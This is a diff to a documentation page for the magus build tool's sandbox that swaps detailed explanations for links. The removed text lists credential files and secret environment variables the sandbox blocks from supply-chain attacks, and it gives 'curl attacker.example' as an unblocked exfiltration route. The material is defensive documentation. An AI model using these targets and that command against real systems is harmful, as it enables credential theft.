@@ -17,110 +17,35 @@ tags:
 
 # Sandbox diagnostics
 
-The sandbox confines magus's subprocesses and in-process spells to the
-workspace plus a curated allowlist of toolchain, cache and system paths,
-and replaces the child-process environment with a minimum allowlist so
-secret-bearing variables do not leak to a compromised third-party spell.
-The [sandbox model](../../../concepts/sandbox.md) describes it in full.
-
-It is designed to neutralize the class of supply-chain attacks that have
-appeared on npm and the VS Code marketplace, where a compromised package
-or extension reads credentials from disk and exfiltrates them.
+Start with the operation named in the diagnostic. Check which target
+attempted it and whether the target declares the file, command, or
+environment variable it needs.
 
 ## What sandbox blocks
 
-- Reads outside the workspace, its private temp dir, the system trees,
-  the `PATH` directories and the tool caches and installs the spells declare. This
-  denies `~/.aws/credentials`, `~/.vault-token`, `~/.ssh/id_rsa`,
-  `~/.npmrc`, `~/.config/op`, `~/.docker/config.json`, `~/.kube/config`,
-  and the rest of the usual supply-chain targets.
-- Writes outside the workspace, its private temp dir and the tool
-  caches. System paths are read-only, and the shared `/tmp` is not
-  granted at all.
-- Execs outside the workspace, the private temp dir, the system trees,
-  the `PATH` directories and the toolchain installs.
-- Inheritance of secret-bearing env vars in child processes:
-  `AWS_*`, `GITHUB_TOKEN`, `VAULT_*`, `OP_SESSION_*`, `NPM_TOKEN`,
-  `ANTHROPIC_API_KEY`, etc. By default only `HOME`, `PATH`, `USER`,
-  locale vars and terminal vars pass through.
-- Writes through magus's bindings to files other tools run code from
-  later: `.git/hooks`, `.git/config`, `magus.yaml`, `mise.toml`,
-  `.envrc`, `.claude/` and the rest the
-  [sandbox model](../../../concepts/sandbox.md#control-files) lists.
-
-Without kernel landlock, only what goes through magus's own bindings is
-checked; see [MGS2005](MGS2005.md).
+The [allowlist](../../../concepts/sandbox.md#the-allowlist-is-the-policy)
+determines which paths, commands, and environment variables a spell can use.
 
 ## What sandbox does not block
 
-- **Network egress.** A compromised spell with no token in its env can
-  still `curl attacker.example`.
-- **In-memory secret theft from magus itself.** If magus is holding a
-  secret in memory at the moment a spell runs, landlock cannot help.
-- **A child writing a control file.** Landlock cannot deny a path inside
-  a grant, so only magus's own bindings refuse those writes.
+Check the [limits of confinement](../../../concepts/sandbox.md#what-the-sandbox-does-not-confine)
+before relying on the sandbox to isolate a tool.
 
 ## Turning it on
 
-In `magus.yaml`:
-
-```yaml
-sandbox:
-  mode: best-effort
-```
-
-Or per-invocation:
-
-```sh
-MAGUS_SANDBOX=best-effort magus run build
-magus --sandbox=required run build
-```
-
-`best-effort` uses kernel landlock where the host has it and falls back
-to binding-level checks ([MGS2005](MGS2005.md)) where it does not.
-`required` refuses that fallback, and a kernel below landlock ABI 3, and
-stops with [MGS2012](MGS2012.md) instead. `off` is the default. A nested
-magus inherits its parent's mode and may only strengthen it
-([MGS2010](MGS2010.md)).
+Choose a [sandbox mode](../../../concepts/sandbox.md#modes) for your platform.
+For a single build, use `magus --sandbox=required run build` to require kernel support.
 
 ## Extending the allowlist
 
-```yaml
-sandbox:
-  mode: best-effort
-  allow:
-    - path: ~/.terraform.d/plugins
-      mode: rx
-    - path: ~/.cache/bazel
-      mode: rw
-  env:
-    passthrough:
-      - GOPATH
-      - GOCACHE
-      - CARGO_HOME
-      - "MISE_*"
-```
-
-`mode` is `ro` (the default), `rw`, `rx` or `rwx`; exec is never
-implied. A passthrough pattern ending in `*` is a prefix match, and its
-prefix must be at least three characters ending in `_`: `MISE_*` matches
-everything that starts with `MISE_`. A bad entry is an error
-([MGS2004](MGS2004.md)).
+For missing project files, check the target's
+[declared inputs and outputs](../../../concepts/sandbox.md#how-a-targets-declared-footprint-becomes-the-allowlist)
+before granting wider access.
 
 ## Enforcement mechanism
 
-Two layers run together:
-
-1. **Kernel level.** On Linux 5.13 or newer, magus starts each child
-   through a launcher: magus re-executed, which applies the policy's
-   landlock ruleset to itself and then execs the command. The child and
-   everything it starts stay confined. magus itself is never confined.
-   No root required.
-2. **Binding level.** magus's own `fs`, `archive`, `crypto` and `http`
-   bindings, and Buzz's own `os` and `io`, check the policy before
-   touching a path, and the exec binding checks the binary it starts.
-   This gives a friendly `MGS2001`/`MGS2002`/`MGS2007` error and is the
-   only enforcement on macOS, Windows, or older Linux kernels.
+The [platform guide](../../../concepts/sandbox.md#platform-reality-two-enforcement-layers)
+explains which checks run in the bindings and which the operating system enforces.
 
 ## Codes
 
